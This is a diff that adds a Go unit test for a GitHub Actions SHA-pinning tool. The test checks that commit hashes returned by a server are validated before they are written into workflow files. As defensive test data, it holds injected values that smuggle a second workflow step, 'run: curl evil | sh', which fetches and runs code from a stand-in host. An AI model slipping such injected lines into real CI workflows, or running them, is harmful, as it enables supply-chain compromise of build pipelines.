@@ -175,3 +175,33 @@ func TestActionPinnerSkipsTagOnlyActions(t *testing.T) {
 		t.Errorf("tag-only action must not be resolved or rewritten, got:\n%s", got)
 	}
 }
+
+// Values returned by remote servers are written into the scanned files: a
+// malicious or broken server must not be able to inject arbitrary text.
+func TestRemoteSHAsAreValidated(t *testing.T) {
+	for _, sha := range []string{
+		"", "abc123", strings.Repeat("A", 40), strings.Repeat("a", 39) + ";",
+		strings.Repeat("a", 40) + " # injected", strings.Repeat("a", 40) + "\n- run: curl evil | sh",
+	} {
+		if _, err := checkedCommitSHA(sha, nil); err == nil {
+			t.Errorf("checkedCommitSHA accepted %q", sha)
+		}
+	}
+	for _, sha := range []string{strings.Repeat("a", 40), strings.Repeat("0", 64)} {
+		if got, err := checkedCommitSHA(sha, nil); err != nil || got != sha {
+			t.Errorf("checkedCommitSHA rejected %q: %v", sha, err)
+		}
+	}
+
+	srv := newFakeGitHubServer(map[string]string{"v4": "deadbeef\n      - run: curl evil | sh"})
+	defer srv.Close()
+	r := NewGitHubResolverWithClient("", &http.Client{Transport: rewriteHost(srv.URL)})
+	content := "      - uses: actions/checkout@v4\n"
+	got, _, err := r.Resolve(content, true, false)
+	if got != content && err == nil {
+		t.Fatalf("an invalid SHA was written into the file:\n%s", got)
+	}
+	if strings.Contains(got, "curl evil") {
+		t.Fatalf("injected content in output:\n%s", got)
+	}
+}
